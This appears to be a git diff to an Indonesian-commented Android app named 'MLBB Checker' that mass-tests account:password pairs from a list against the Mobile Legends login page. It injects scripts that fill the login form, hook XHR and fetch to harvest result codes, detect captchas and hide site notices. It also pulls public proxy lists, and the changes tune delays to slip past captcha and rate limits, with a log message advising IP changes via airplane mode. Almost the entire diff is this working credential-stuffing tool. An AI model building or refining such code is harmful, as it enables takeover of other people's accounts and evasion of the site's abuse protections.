@@ -5,7 +5,6 @@ import android.net.Uri
 import android.os.Bundle
 import android.os.Environment
 import android.provider.Settings
-import android.view.View
 import android.webkit.*
 import android.widget.Button
 import android.widget.FrameLayout
@@ -45,12 +44,15 @@ class MainActivity : ComponentActivity() {
     private val proxyLock = Any()
     private val ioExecutor = Executors.newSingleThreadExecutor()
 
+    // ===== TUNE DI SINI =====
+    private val DELAY_BETWEEN = 2500L   // ms antar akun normal (naikin kalau captcha sering)
+    private val CAPTCHA_COOLDOWN = 6000L // ms cooldown kalau captcha
+    private val MAX_RETRY = 3
+
     private val proxySources = listOf(
         "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http&timeout=10000&country=id,sg,my,th,vn,ph,jp,kr&ssl=all&anonymity=all",
         "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt",
-        "https://raw.githubusercontent.com/ShiftyTR/Proxy-List/master/http.txt",
         "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/http.txt",
-        "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/socks4.txt",
         "https://raw.githubusercontent.com/roosterkid/openproxylist/main/HTTPS_RAW.txt"
     )
 
@@ -62,13 +64,6 @@ class MainActivity : ComponentActivity() {
         val dir = File(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS), "@@Checker")
         if (!dir.exists()) dir.mkdirs()
         return dir
-    }
-
-    // ProxyController dihapus karena hidden API - ganti dengan no-op
-    private fun setWebViewProxy(proxy: String?) {
-        // Proxy rotation tidak bisa di level Android tanpa root/hidden API
-        // WebView akan pakai koneksi default HP
-        // Proxy list tetap di-fetch untuk logging
     }
 
     override fun onCreate(b: Bundle?) {
@@ -162,7 +157,7 @@ class MainActivity : ComponentActivity() {
                 totalNew += newProxies.size
             } catch (e: Exception) {}
         }
-        runOnUiThread { webView.evaluateJavascript("log('proxy pool: ${proxies.size} (+$totalNew)')", null) }
+        runOnUiThread { webView.evaluateJavascript("log('proxy pool: ${proxies.size} (+$totalNew) [info-only, WebView pakai IP HP]')", null) }
     }
     private fun getNextProxy(): String? {
         synchronized(proxyLock) {
@@ -231,20 +226,26 @@ class MainActivity : ComponentActivity() {
         webView.evaluateJavascript("doLogin('${esc(item.first)}','${esc(item.second)}')", null)
     }
 
+    private fun goNextDelayed() {
+        webView.postDelayed({ if (!paused) next() }, DELAY_BETWEEN)
+    }
+
+    // ===== CAPTCHA: cooldown panjang + reload, bukan retry cepet =====
     private fun requeueWithNewProxy(reason: String) {
         val parts = currentEntry.split(":", limit = 2)
         val key = parts[0]
         val n = (retries[key] ?: 0) + 1
-        if (n > 4) {
+        if (n > MAX_RETRY) {
             other.add(currentEntry); retries.remove(key)
-            currentEntry = ""; busy = false; saveProgressNow(); next(); return
+            currentEntry = ""; busy = false; saveProgressNow(); goNextDelayed(); return
         }
         retries[key] = n
         if (parts.size == 2) queue.addFirst(parts[0] to parts[1])
         currentEntry = ""; busy = false
-        webView.evaluateJavascript("log('[$reason] retry #$n');", null)
+        val cooldown = CAPTCHA_COOLDOWN + n * 2000L
+        webView.evaluateJavascript("log('[$reason] retry #$n, cooldown ${cooldown/1000}s (IP rate-limit, ganti WiFi/airplane-mode biar cepet)');", null)
         needReloadNext = true
-        webView.postDelayed({ webView.loadUrl("https://mtacc.mobilelegends.com/v3.0/inapp/login-new") }, 400)
+        webView.postDelayed({ webView.loadUrl("https://mtacc.mobilelegends.com/v3.0/inapp/login-new") }, cooldown)
     }
 
     private fun handleResult(code: Int) {
@@ -262,7 +263,7 @@ class MainActivity : ComponentActivity() {
         }
         currentEntry = ""; busy = false; saveProgressNow()
         if (reload) { needReloadNext = true; webView.postDelayed({ webView.loadUrl("https://mtacc.mobilelegends.com/v3.0/inapp/login-new") }, 400) }
-        else next()
+        else goNextDelayed()
     }
 
     private fun selesai() {
@@ -285,8 +286,9 @@ class MainActivity : ComponentActivity() {
 
     companion object {
         private val JS_INJECT = """
+function killToast(){var s=document.getElementById('killtoast');if(!s){s=document.createElement('style');s.id='killtoast';s.textContent='.toast,.Toast,[class*=toast]{display:none!important}';document.head.appendChild(s);}var t=document.querySelectorAll('.toast,.Toast,[class*=toast]');for(var i=0;i<t.length;i++)t[i].style.display='none';}
 function ensureLog(){var b=document.getElementById('mllog');if(!b){b=document.createElement('div');b.id='mllog';b.style='position:fixed;left:0;right:0;bottom:0;max-height:40vh;overflow:auto;background:#000;color:#0f0;font:12px monospace;padding:6px;z-index:999999;';document.body.appendChild(b);}return b;}
-function log(m){var b=ensureLog();var d=document.createElement('div');d.textContent=new Date().toLocaleTimeString()+' '+m;b.appendChild(d);b.scrollTop=b.scrollHeight;}
+function log(m){var b=ensureLog();var d=document.createElement('div');d.textContent=new Date().toLocaleTimeString()+' '+m;b.appendChild(d);b.scrollTop=b.scrollHeight;killToast();}
 function hasCaptcha(){var t=document.body?document.body.innerText:'';return /slide to verify|Access Verification|not a robot/i.test(t);}
 function showPicker(){if(document.getElementById('mlpick'))return;var d=document.createElement('div');d.id='mlpick';d.style='position:fixed;top:0;left:0;right:0;bottom:0;background:#111;color:#fff;font:16px monospace;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:999998;';d.innerHTML='<h2 style=color:#0f0>MLBB Checker</h2><p>Pilih file list.txt</p><button id="btnPick" style="padding:14px 28px;font-size:16px;background:#007bff;color:#fff;border:none;border-radius:8px;margin:8px;">PILIH FILE</button><button id="btnResume" style="padding:14px 28px;font-size:16px;background:#28a745;color:#fff;border:none;border-radius:8px;margin:8px;">RESUME</button>';document.querySelector('#btnPick').onclick=function(){AndroidBridge.pickFile();};document.querySelector('#btnResume').onclick=function(){AndroidBridge.resumeFromProgress();};document.body.appendChild(d);}
 function hidePicker(){var p=document.getElementById('mlpick');if(p)p.remove();}
@@ -295,7 +297,7 @@ XMLHttpRequest.prototype.open=function(m,u){this.__u=u;return XO.apply(this,argu
 XMLHttpRequest.prototype.send=function(){var s=this;s.addEventListener('load',function(){try{if(String(s.__u).indexOf('accountmtapi')>=0){var d=JSON.parse(s.responseText);log('XHR '+window.__acc+' code='+d.code+' msg='+(d.message||''));AndroidBridge.onResult(JSON.stringify({acc:window.__acc,code:d.code,msg:d.message}));}}catch(e){log('XHR parse err');}});return XS.apply(this,arguments);};
 var OF=window.fetch;window.fetch=async function(){var a=arguments;var r=await OF.apply(null,a);try{if(String(a[0]).indexOf('accountmtapi')>=0){var d=await r.clone().json();log('FETCH '+window.__acc+' code='+d.code);AndroidBridge.onResult(JSON.stringify({acc:window.__acc,code:d.code,msg:d.message}));}}catch(e){}return r;};
 function setVal(el,v){var d=Object.getOwnPropertyDescriptor(Object.getPrototypeOf(el),'value');d.set.call(el,v);el.dispatchEvent(new Event('input',{bubbles:true}));el.dispatchEvent(new Event('change',{bubbles:true}));}
-function doLogin(acc,pwd,t){t=t||0;window.__acc=acc;
+function doLogin(acc,pwd,t){t=t||0;window.__acc=acc;killToast();
   if(hasCaptcha()){log('captcha deteksi awal');AndroidBridge.onCaptcha();return;}
   var ins=[].slice.call(document.querySelectorAll('input'));var p=ins.filter(function(i){return i.type==='password';})[0];var u=ins.filter(function(i){return i.type!=='password';})[0];
   if(!u||!p){if(t<15){setTimeout(function(){doLogin(acc,pwd,t+1);},400);}else{log('NO INPUT');AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));}return;}
